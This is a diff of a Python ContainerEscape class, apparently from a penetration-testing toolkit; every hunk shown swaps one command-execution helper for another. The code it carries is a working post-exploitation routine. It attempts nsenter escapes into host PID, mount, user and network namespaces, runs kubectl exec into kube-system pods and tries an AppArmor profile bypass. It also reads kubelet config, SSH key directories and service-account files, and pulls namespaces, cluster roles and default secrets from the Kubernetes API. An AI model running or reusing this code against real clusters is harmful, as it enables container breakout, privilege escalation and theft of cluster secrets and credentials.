                 "cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt 2>/dev/null | head -3"
             )
             output_parts.append(f"[*] CA cert present: {'yes' if sa_ca else 'no'}")
@@ -1104,11 +1104,11 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Checking kubectl availability...")
-            kubectl_check = self.run_command("which kubectl 2>/dev/null || echo 'kubectl not found'")
+            kubectl_check = safe_exec.sh_text("which kubectl 2>/dev/null || echo 'kubectl not found'")
             output_parts.append(f"[*] Kubectl: {kubectl_check}")
 
             output_parts.append("[*] Checking kubeconfig...")
-            kubeconfig = self.run_command(
+            kubeconfig = safe_exec.sh_text(
                 "ls -la /etc/kubernetes/kubeconfig 2>/dev/null || "
                 "ls -la ~/.kube/config 2>/dev/null || "
                 "echo 'kubeconfig_not_found'"
@@ -1116,25 +1116,25 @@ class ContainerEscape:
             output_parts.append(f"[*] Kubeconfig: {kubeconfig}")
 
             output_parts.append("[*] Checking for in-cluster kubectl access...")
-            kubectl_cluster = self.run_command(
+            kubectl_cluster = safe_exec.sh_text(
                 "kubectl cluster-info 2>/dev/null || echo 'kubectl_cluster_failed'"
             )
             output_parts.append(f"[*] Cluster info: {kubectl_cluster}")
 
             output_parts.append("[*] Listing available pods...")
-            pods = self.run_command(
+            pods = safe_exec.sh_text(
                 "kubectl get pods --all-namespaces 2>/dev/null | head -20"
             )
             output_parts.append(f"[*] Pods:\n{pods}")
 
             output_parts.append("[*] Checking for node exec capabilities...")
-            node_exec = self.run_command(
+            node_exec = safe_exec.sh_text(
                 "kubectl get nodes 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Nodes: {node_exec}")
 
             output_parts.append("[*] Attempting kubectl exec to host...")
-            exec_result = self.run_command(
+            exec_result = safe_exec.sh_text(
                 "kubectl exec --namespace kube-system $(kubectl get pods --namespace kube-system "
                 "-l component=kube-controller-manager -o name 2>/dev/null | head -1) "
                 "-- ls / 2>/dev/null | head -10",
@@ -1156,31 +1156,31 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Checking SSH availability...")
-            ssh_check = self.run_command("which ssh 2>/dev/null || echo 'ssh not found'")
+            ssh_check = safe_exec.sh_text("which ssh 2>/dev/null || echo 'ssh not found'")
             output_parts.append(f"[*] SSH client: {ssh_check}")
 
             output_parts.append("[*] Checking for SSH keys...")
-            ssh_keys = self.run_command(
+            ssh_keys = safe_exec.sh_text(
                 "ls -la /root/.ssh/ 2>/dev/null || ls -la /home/*/.ssh/ 2>/dev/null || echo 'no_ssh_keys'"
             )
             output_parts.append(f"[*] SSH keys: {ssh_keys}")
 
             output_parts.append("[*] Checking for node IP...")
-            node_ip = self.run_command(
+            node_ip = safe_exec.sh_text(
                 "curl -sk https://127.0.0.1:10250/hostname 2>/dev/null || "
                 "echo $KUBERNETES_SERVICE_HOST 2>/dev/null"
             )
             output_parts.append(f"[*] Node IP: {node_ip}")
 
             output_parts.append("[*] Checking kubelet API for node info...")
-            kubelet_info = self.run_command(
+            kubelet_info = safe_exec.sh_text(
                 "curl -sk https://127.0.0.1:10250/pods 2>/dev/null | head -100",
                 timeout=15
             )
             output_parts.append(f"[*] Kubelet pods: {kubelet_info[:500]}")
 
             output_parts.append("[*] Checking for kubelet credentials...")
-            kubelet_creds = self.run_command(
+            kubelet_creds = safe_exec.sh_text(
                 "cat /var/lib/kubelet/config.yaml 2>/dev/null | head -20 || "
                 "echo 'kubelet_config_not_found'"
             )
@@ -1206,27 +1206,27 @@ class ContainerEscape:
             output_parts.append(f"[*] API version:\n{api_check}")
 
             output_parts.append("[*] Checking for anonymous auth...")
-            anon_check = self.run_command(
+            anon_check = safe_exec.sh_text(
                 "curl -sk https://kubernetes.default.svc:443/api/v1/namespaces 2>/dev/null | head -5",
                 timeout=15
             )
             output_parts.append(f"[*] Anonymous access:\n{anon_check}")
 
             output_parts.append("[*] Listing namespaces...")
-            namespaces = self.run_command(
+            namespaces = safe_exec.sh_text(
                 "curl -sk https://kubernetes.default.svc:443/api/v1/namespaces 2>/dev/null | head -20",
                 timeout=15
             )
             output_parts.append(f"[*] Namespaces:\n{namespaces}")
 
             output_parts.append("[*] Checking for RBAC bypass...")
-            rbac_check = self.run_command(
+            rbac_check = safe_exec.sh_text(
                 "curl -sk https://kubernetes.default.svc:443/apis/rbac.authorization.k8s.io/v1/clusterroles 2>/dev/null | head -10",
                 timeout=15)
             output_parts.append(f"[*] Cluster roles:\n{rbac_check}")
 
             output_parts.append("[*] Checking for exposed secrets...")
-            secrets = self.run_command(
+            secrets = safe_exec.sh_text(
                 "curl -sk https://kubernetes.default.svc:443/api/v1/namespaces/default/secrets 2>/dev/null | head -20",
                 timeout=15
             )
@@ -1252,21 +1252,21 @@ class ContainerEscape:
             output_parts.append(f"[*] Kubelet health: {kubelet_health}")
 
             output_parts.append("[*] Checking kubelet endpoints...")
-            kubelet_pods = self.run_command(
+            kubelet_pods = safe_exec.sh_text(
                 "curl -sk https://127.0.0.1:10250/pods 2>/dev/null | head -100",
                 timeout=15
             )
             output_parts.append(f"[*] Kubelet pods:\n{kubelet_pods[:500]}")
 
             output_parts.append("[*] Checking kubelet stats...")
-            kubelet_stats = self.run_command(
+            kubelet_stats = safe_exec.sh_text(
                 "curl -sk https://127.0.0.1:10250/stats/summary 2>/dev/null | head -50",
                 timeout=15
             )
             output_parts.append(f"[*] Kubelet stats:\n{kubelet_stats[:500]}")
 
             output_parts.append("[*] Checking kubelet logs endpoint...")
-            kubelet_logs = self.run_command(
+            kubelet_logs = safe_exec.sh_text(
                 "curl -sk https://127.0.0.1:10250/containerLogs/default/pod-name/container 2>/dev/null | head -20",
                 timeout=15
             )
@@ -1305,7 +1305,7 @@ class ContainerEscape:
             output_parts.append(f"[*] Socket access: {socket_check}")
 
             output_parts.append("[*] Listing containerd containers...")
-            containers = self.run_command(
+            containers = safe_exec.sh_text(
                 "ctr -a /run/containerd/containerd.sock containers ls 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Containers:\n{containers}")
@@ -1317,7 +1317,7 @@ class ContainerEscape:
             output_parts.append(f"[*] Namespaces:\n{namespaces}")
 
             output_parts.append("[*] Checking containerd images...")
-            images = self.run_command(
+            images = safe_exec.sh_text(
                 "ctr -a /run/containerd/containerd.sock images ls 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Images:\n{images}")
@@ -1342,25 +1342,25 @@ class ContainerEscape:
             output_parts.append(f"[*] Docker socket: {docker_sock}")
 
             output_parts.append("[*] Testing Docker socket access...")
-            docker_test = self.run_command(
+            docker_test = safe_exec.sh_text(
                 "docker version 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Docker access:\n{docker_test}")
 
             output_parts.append("[*] Listing Docker containers...")
-            docker_containers = self.run_command(
+            docker_containers = safe_exec.sh_text(
                 "docker ps 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Docker containers:\n{docker_containers}")
 
             output_parts.append("[*] Listing Docker images...")
-            docker_images = self.run_command(
+            docker_images = safe_exec.sh_text(
                 "docker images 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Docker images:\n{docker_images}")
 
             output_parts.append("[*] Checking Docker daemon info...")
-            docker_info = self.run_command(
+            docker_info = safe_exec.sh_text(
                 "docker info 2>/dev/null | head -20"
             )
             output_parts.append(f"[*] Docker info:\n{docker_info}")
@@ -1379,37 +1379,37 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Enumerating mounted volumes...")
-            volumes = self.run_command(
+            volumes = safe_exec.sh_text(
                 "mount | grep -v 'proc\\|sys\\|dev\\|cgroup' 2>/dev/null"
             )
             output_parts.append(f"[*] Mounted volumes:\n{volumes}")
 
             output_parts.append("[*] Checking for NFS mounts...")
-            nfs_mounts = self.run_command(
+            nfs_mounts = safe_exec.sh_text(
                 "mount | grep nfs 2>/dev/null || echo 'no_nfs'"
             )
             output_parts.append(f"[*] NFS mounts: {nfs_mounts}")
 
             output_parts.append("[*] Checking for Ceph/RBD mounts...")
-            rbd_mounts = self.run_command(
+            rbd_mounts = safe_exec.sh_text(
                 "mount | grep -E 'rbd|ceph' 2>/dev/null || echo 'no_ceph'"
             )
             output_parts.append(f"[*] Ceph mounts: {rbd_mounts}")
 
             output_parts.append("[*] Checking for ISCSI mounts...")
-            iscsi_mounts = self.run_command(
+            iscsi_mounts = safe_exec.sh_text(
                 "mount | grep iscsi 2>/dev/null || echo 'no_iscsi'"
             )
             output_parts.append(f"[*] ISCSI mounts: {iscsi_mounts}")
 
             output_parts.append("[*] Checking for ConfigMap/Secret mounts...")
-            cm_mounts = self.run_command(
+            cm_mounts = safe_exec.sh_text(
                 "ls -la /etc/config/ 2>/dev/null || ls -la /var/run/secrets/ 2>/dev/null"
             )
             output_parts.append(f"[*] Config mounts:\n{cm_mounts}")
 
             output_parts.append("[*] Attempting host access via volume mount...")
-            host_access = self.run_command(
+            host_access = safe_exec.sh_text(
                 "find / -maxdepth 3 -name 'shadow' -o -name 'passwd' 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Sensitive files found:\n{host_access}")
@@ -1428,31 +1428,31 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Checking init container status...")
-            init_status = self.run_command(
+            init_status = safe_exec.sh_text(
                 "cat /etc/podinfo/labels 2>/dev/null || echo 'no_pod_info'"
             )
             output_parts.append(f"[*] Pod info: {init_status}")
 
             output_parts.append("[*] Checking for init container artifacts...")
-            init_artifacts = self.run_command(
+            init_artifacts = safe_exec.sh_text(
                 "ls -la /var/lib/kubelet/pods/ 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Kubelet pods dir:\n{init_artifacts}")
 
             output_parts.append("[*] Checking for completed init containers...")
-            init_containers = self.run_command(
+            init_containers = safe_exec.sh_text(
                 "cat /proc/1/status | grep -i name 2>/dev/null"
             )
             output_parts.append(f"[*] Process name: {init_containers}")
 
             output_parts.append("[*] Checking for volume mounts from init containers...")
-            vol_mounts = self.run_command(
+            vol_mounts = safe_exec.sh_text(
                 "cat /proc/1/mountinfo 2>/dev/null | grep -v 'proc\\|sys\\|dev\\|cgroup' | head -20"
             )
             output_parts.append(f"[*] Volume mounts:\n{vol_mounts}")
 
             output_parts.append("[*] Checking for host PID access via init containers...")
-            host_pid = self.run_command(
+            host_pid = safe_exec.sh_text(
                 "nsenter -t 1 -p -- ps aux 2>/dev/null | head -10",
                 timeout=15
             )
@@ -1472,43 +1472,43 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Analyzing security context...")
-            security_context = self.run_command(
+            security_context = safe_exec.sh_text(
                 "cat /proc/1/status | grep -i cap 2>/dev/null"
             )
             output_parts.append(f"[*] Security context:\n{security_context}")
 
             output_parts.append("[*] Checking for privilege escalation...")
-            cap_eff = self.run_command(
+            cap_eff = safe_exec.sh_text(
                 "grep CapEff /proc/1/status | awk '{print $2}'"
             )
             output_parts.append(f"[*] Effective capabilities: {cap_eff}")
 
             output_parts.append("[*] Checking SELinux status...")
-            selinux = self.run_command(
+            selinux = safe_exec.sh_text(
                 "getenforce 2>/dev/null || echo 'SELinux_not_available'"
             )
             output_parts.append(f"[*] SELinux: {selinux}")
 
             output_parts.append("[*] Checking AppArmor status...")
-            apparmor = self.run_command(
+            apparmor = safe_exec.sh_text(
                 "cat /proc/1/attr/current 2>/dev/null || echo 'AppArmor_not_available'"
             )
             output_parts.append(f"[*] AppArmor: {apparmor}")
 
             output_parts.append("[*] Checking seccomp profile...")
-            seccomp = self.run_command(
+            seccomp = safe_exec.sh_text(
                 "cat /proc/1/status | grep Seccomp 2>/dev/null"
             )
             output_parts.append(f"[*] Seccomp: {seccomp}")
 
             output_parts.append("[*] Checking for privilege escalation vectors...")
-            privesc = self.run_command(
+            privesc = safe_exec.sh_text(
                 "find / -perm -4000 -type f 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] SUID binaries:\n{privesc}")
 
             output_parts.append("[*] Checking for writable sensitive paths...")
-            writable = self.run_command(
+            writable = safe_exec.sh_text(
                 "find /etc -writable -type f 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Writable /etc files:\n{writable}")
@@ -1543,20 +1543,20 @@ class ContainerEscape:
             output_parts.append(f"[*] Namespace links:\n{ns_info}")
 
             output_parts.append("[*] Attempting namespace escape via unshare...")
-            unshare_result = self.run_command(
+            unshare_result = safe_exec.sh_text(
                 "unshare --mount --propagation=slave /bin/sh -c 'echo unshare_success' 2>/dev/null || "
                 "echo 'unshare_failed'"
             )
             output_parts.append(f"[*] Unshare result: {unshare_result}")
 
             output_parts.append("[*] Checking for namespace leaks...")
-            ns_leak = self.run_command(
+            ns_leak = safe_exec.sh_text(
                 "ls -la /proc/*/ns/ 2>/dev/null | head -20"
             )
             output_parts.append(f"[*] Namespace leaks:\n{ns_leak}")
 
             output_parts.append("[*] Attempting namespace escape via setns...")
-            setns_result = self.run_command(
+            setns_result = safe_exec.sh_text(
                 "nsenter --all --target 1 -- sh -c 'echo setns_success; id' 2>/dev/null || "
                 "echo 'setns_failed'"
             )
@@ -1576,13 +1576,13 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Analyzing current capabilities...")
-            caps = self.run_command(
+            caps = safe_exec.sh_text(
                 "cat /proc/1/status | grep Cap"
             )
             output_parts.append(f"[*] Capabilities:\n{caps}")
 
             output_parts.append("[*] Decoding capability bits...")
-            cap_hex = self.run_command(
+            cap_hex = safe_exec.sh_text(
                 "grep CapEff /proc/1/status | awk '{print $2}'"
             )
             output_parts.append(f"[*] CapEff hex: {cap_hex}")
@@ -1604,14 +1604,14 @@ class ContainerEscape:
                         output_parts.append("[+] CAP_NET_RAW is present!")
 
             output_parts.append("[*] Testing capability-based escape...")
-            cap_test = self.run_command(
+            cap_test = safe_exec.sh_text(
                 "mount -t tmpfs tmpfs /tmp/cap_test 2>/dev/null && echo 'cap_mount_works' || "
                 "echo 'cap_mount_failed'"
             )
             output_parts.append(f"[*] Capability mount test: {cap_test}")
 
             output_parts.append("[*] Checking for capability inheritance...")
-            inherit = self.run_command(
+            inherit = safe_exec.sh_text(
                 "grep CapBnd /proc/1/status | awk '{print $2}'"
             )
             output_parts.append(f"[*] Bounding capabilities: {inherit}")
@@ -1630,13 +1630,13 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Checking seccomp status...")
-            seccomp_status = self.run_command(
+            seccomp_status = safe_exec.sh_text(
                 "cat /proc/1/status | grep Seccomp"
             )
             output_parts.append(f"[*] Seccomp status: {seccomp_status}")
 
             output_parts.append("[*] Checking seccomp mode...")
-            seccomp_mode = self.run_command(
+            seccomp_mode = safe_exec.sh_text(
                 "cat /proc/self/status | grep Seccomp"
             )
             output_parts.append(f"[*] Self seccomp: {seccomp_mode}")
@@ -1657,13 +1657,13 @@ class ContainerEscape:
                 output_parts.append(f"[*] {name}: {'blocked' if name in blocked_syscalls else 'allowed'}")
 
             output_parts.append("[*] Checking seccomp filter count...")
-            filter_count = self.run_command(
+            filter_count = safe_exec.sh_text(
                 "cat /proc/self/status | grep -c Seccomp 2>/dev/null"
             )
             output_parts.append(f"[*] Seccomp filters: {filter_count}")
 
             output_parts.append("[*] Attempting seccomp bypass via ptrace...")
-            ptrace_bypass = self.run_command(
+            ptrace_bypass = safe_exec.sh_text(
                 "strace -e trace=none ls / 2>/dev/null && echo 'ptrace_works' || echo 'ptrace_blocked'",
                 timeout=10
             )
@@ -1683,20 +1683,20 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Checking AppArmor status...")
-            apparmor_status = self.run_command(
+            apparmor_status = safe_exec.sh_text(
                 "cat /proc/1/attr/current 2>/dev/null || echo 'AppArmor_not_available'"
             )
             output_parts.append(f"[*] AppArmor profile: {apparmor_status}")
 
             output_parts.append("[*] Checking AppArmor enforcement...")
-            enforcement = self.run_command(
+            enforcement = safe_exec.sh_text(
                 "cat /sys/module/apparmor/parameters/enabled 2>/dev/null || "
                 "echo 'apparmor_not_loaded'"
             )
             output_parts.append(f"[*] Enforcement: {enforcement}")
 
             output_parts.append("[*] Checking for unconfined processes...")
-            unconfined = self.run_command(
+            unconfined = safe_exec.sh_text(
                 "cat /proc/*/attr/current 2>/dev/null | grep unconfined | head -5"
             )
             output_parts.append(f"[*] Unconfined processes: {unconfined}")
@@ -1715,7 +1715,7 @@ class ContainerEscape:
                 output_parts.append(f"[*] {name}: {'restricted' if name in restricted_ops else 'allowed'}")
 
             output_parts.append("[*] Checking for AppArmor profile bypass...")
-            profile_bypass = self.run_command(
+            profile_bypass = safe_exec.sh_text(
                 "echo 'unconfined' > /proc/self/attr/current 2>/dev/null && echo 'bypass_works' || "
                 "echo 'bypass_failed'"
             )
@@ -1735,19 +1735,19 @@ class ContainerEscape:
             output_parts = []
 
             output_parts.append("[*] Checking SELinux status...")
-            selinux_status = self.run_command(
+            selinux_status = safe_exec.sh_text(
                 "getenforce 2>/dev/null || echo 'SELinux_not_available'"
             )
             output_parts.append(f"[*] SELinux status: {selinux_status}")
 
             output_parts.append("[*] Checking SELinux context...")
-            selinux_context = self.run_command(
+            selinux_context = safe_exec.sh_text(
                 "ls -Z / 2>/dev/null | head -10 || echo 'context_not_available'"
             )
             output_parts.append(f"[*] SELinux context:\n{selinux_context}")
 
             output_parts.append("[*] Checking SELinux policy...")
-            selinux_policy = self.run_command(
+            selinux_policy = safe_exec.sh_text(
                 "semanage boolean -l 2>/dev/null | head -10 || "
                 "cat /etc/selinux/config 2>/dev/null"
             )
@@ -1769,7 +1769,7 @@ class ContainerEscape:
             output_parts.append(f"[*] SELinux procfs: {procfs_bypass}")
 
             output_parts.append("[*] Checking SELinux booleans...")
-            booleans = self.run_command(
+            booleans = safe_exec.sh_text(
                 "getsebool -a 2>/dev/null | head -20 || echo 'getsebool_not_available'"
             )
             output_parts.append(f"[*] SELinux booleans:\n{booleans}")
@@ -1799,19 +1799,19 @@ class ContainerEscape:
             output_parts.append(f"[*] GID map: {gid_map}")
 
             output_parts.append("[*] Checking for user namespace creation capability...")
-            unshare_test = self.run_command(
+            unshare_test = safe_exec.sh_text(
                 "unshare -U id 2>/dev/null || echo 'user_namespace_not_allowed'"
             )
             output_parts.append(f"[*] User namespace unshare: {unshare_test}")
 
             output_parts.append("[*] Checking /proc/setgroups access...")
-            setgroups = self.run_command(
+            setgroups = safe_exec.sh_text(
                 "cat /proc/1/setgroups 2>/dev/null || echo 'setgroups_not_readable'"
             )
             output_parts.append(f"[*] Setgroups: {setgroups}")
 
             output_parts.append("[*] Attempting user namespace escape...")
-            ns_escape = self.run_command(
+            ns_escape = safe_exec.sh_text(
                 "nsenter -t 1 -U -- sh -c 'echo user_ns_escape_success; id' 2>/dev/null || "
                 "echo 'user_ns_escape_failed'",
                 timeout=15
@@ -1840,7 +1840,7 @@ class ContainerEscape:
             output_parts.append(f"[*] PID namespace: {pid_ns}")
 
             output_parts.append("[*] Counting visible processes...")
-            visible_pids = self.run_command(
+            visible_pids = safe_exec.sh_text(
                 "ls /proc/ | grep -E '^[0-9]+$' | wc -l"
             )
             output_parts.append(f"[*] Visible PIDs: {visible_pids}")
@@ -1852,7 +1852,7 @@ class ContainerEscape:
             output_parts.append(f"[*] PID namespace: {ns_level}")
 
             output_parts.append("[*] Attempting PID namespace escape...")
-            pid_escape = self.run_command(
+            pid_escape = safe_exec.sh_text(
                 "nsenter -t 1 -p -- sh -c 'echo pid_ns_escape_success; ps aux | head -5' 2>/dev/null || "
                 "echo 'pid_ns_escape_failed'",
                 timeout=15
@@ -1860,13 +1860,13 @@ class ContainerEscape:
             output_parts.append(f"[*] PID namespace escape: {pid_escape}")
 
             output_parts.append("[*] Checking for host PID visibility...")
-            host_pids = self.run_command(
+            host_pids = safe_exec.sh_text(
                 "ls /proc/ | grep -E '^[0-9]+$' | sort -n | tail -10"
             )
             output_parts.append(f"[*] Host PIDs visible:\n{host_pids}")
 
             output_parts.append("[*] Checking for init process access...")
-            init_access = self.run_command(
+            init_access = safe_exec.sh_text(
                 "cat /proc/1/status 2>/dev/null | head -20"
             )
             output_parts.append(f"[*] Init process status:\n{init_access}")
@@ -1889,17 +1889,17 @@ class ContainerEscape:
             output_parts.append(f"[*] Mount namespace: {mount_ns}")
 
             output_parts.append("[*] Listing current mounts...")
-            mounts = self.run_command("mount 2>/dev/null | head -30")
+            mounts = safe_exec.sh_text("mount 2>/dev/null | head -30")
             output_parts.append(f"[*] Mounts:\n{mounts}")
 
             output_parts.append("[*] Checking mount propagation...")
-            propagation = self.run_command(
+            propagation = safe_exec.sh_text(
                 "cat /proc/1/mountinfo 2>/dev/null | grep -E 'shared|private|slave' | head -10"
             )
             output_parts.append(f"[*] Mount propagation:\n{propagation}")
 
             output_parts.append("[*] Attempting mount namespace escape...")
-            mount_escape = self.run_command(
+            mount_escape = safe_exec.sh_text(
                 "nsenter -t 1 -m -- sh -c 'echo mount_ns_escape_success; mount | head -10' 2>/dev/null || "
                 "echo 'mount_ns_escape_failed'",
                 timeout=15
@@ -1907,13 +1907,13 @@ class ContainerEscape:
             output_parts.append(f"[*] Mount namespace escape: {mount_escape}")
 
             output_parts.append("[*] Checking for writable mount points...")
-            writable_mounts = self.run_command(
+            writable_mounts = safe_exec.sh_text(
                 "cat /proc/1/mountinfo 2>/dev/null | grep 'rw,' | head -10"
             )
             output_parts.append(f"[*] Writable mounts:\n{writable_mounts}")
 
             output_parts.append("[*] Checking for tmpfs mounts...")
-            tmpfs = self.run_command(
+            tmpfs = safe_exec.sh_text(
                 "mount | grep tmpfs 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Tmpfs mounts:\n{tmpfs}")
@@ -1936,19 +1936,19 @@ class ContainerEscape:
             output_parts.append(f"[*] Network namespace: {net_ns}")
 
             output_parts.append("[*] Listing network interfaces...")
-            interfaces = self.run_command(
+            interfaces = safe_exec.sh_text(
                 "ip link show 2>/dev/null || ifconfig 2>/dev/null | head -30"
             )
             output_parts.append(f"[*] Interfaces:\n{interfaces}")
 
             output_parts.append("[*] Checking network configuration...")
-            net_config = self.run_command(
+            net_config = safe_exec.sh_text(
                 "ip addr show 2>/dev/null | head -40"
             )
             output_parts.append(f"[*] Network config:\n{net_config}")
 
             output_parts.append("[*] Checking routing table...")
-            routes = self.run_command(
+            routes = safe_exec.sh_text(
                 "ip route show 2>/dev/null || route -n 2>/dev/null | head -15"
             )
             output_parts.append(f"[*] Routes:\n{routes}")
@@ -1960,7 +1960,7 @@ class ContainerEscape:
             output_parts.append(f"[*] DNS config:\n{dns}")
 
             output_parts.append("[*] Checking for network namespace escape...")
-            net_escape = self.run_command(
+            net_escape = safe_exec.sh_text(
                 "nsenter -t 1 -n -- ip addr show 2>/dev/null | head -20 || "
                 "echo 'network_ns_escape_failed'",
                 timeout=15
@@ -1985,7 +1985,7 @@ class ContainerEscape:
             output_parts.append(f"[*] Resource limits:\n{ulimits}")
 
             output_parts.append("[*] Checking cgroup resource limits...")
-            cgroup_limits = self.run_command(
+            cgroup_limits = safe_exec.sh_text(
                 "cat /sys/fs/cgroup/memory/memory.limit_in_bytes 2>/dev/null || "
                 "cat /sys/fs/cgroup/memory.max 2>/dev/null || "
                 "echo 'cgroup_limits_not_found'"
@@ -1993,7 +1993,7 @@ class ContainerEscape:
             output_parts.append(f"[*] Memory limit: {cgroup_limits}")
 
             output_parts.append("[*] Checking CPU limits...")
-            cpu_limits = self.run_command(
+            cpu_limits = safe_exec.sh_text(
                 "cat /sys/fs/cgroup/cpu/cpu.cfs_quota_us 2>/dev/null || "
                 "cat /sys/fs/cgroup/cpu.max 2>/dev/null || "
                 "echo 'cpu_limits_not_found'"
@@ -2001,26 +2001,26 @@ class ContainerEscape:
             output_parts.append(f"[*] CPU limit: {cpu_limits}")
 
             output_parts.append("[*] Checking PID limits...")
-            pid_limits = self.run_command(
+            pid_limits = safe_exec.sh_text(
                 "cat /sys/fs/cgroup/pids/pids.max 2>/dev/null || "
                 "echo 'pid_limits_not_found'"
             )
             output_parts.append(f"[*] PID limit: {pid_limits}")
 
             output_parts.append("[*] Checking for fork bomb protection...")
-            fork_test = self.run_command(
+            fork_test = safe_exec.sh_text(
                 "bash -c 'ulimit -u 2>/dev/null || echo ulimit_unlimited'"
             )
             output_parts.append(f"[*] Process limit: {fork_test}")
 
             output_parts.append("[*] Attempting resource limit bypass...")
-            bypass = self.run_command(
+            bypass = safe_exec.sh_text(
                 "cat /proc/self/cgroup 2>/dev/null | head -10"
             )
             output_parts.append(f"[*] Cgroup membership:\n{bypass}")
 
             output_parts.append("[*] Checking for cgroup escape...")
-            cgroup_escape = self.run_command(
+            cgroup_escape = safe_exec.sh_text(
                 "ls -la /sys/fs/cgroup/ 2>/dev/null | head -15"
             )
             output_parts.append(f"[*] Cgroup filesystem:\n{cgroup_escape}")
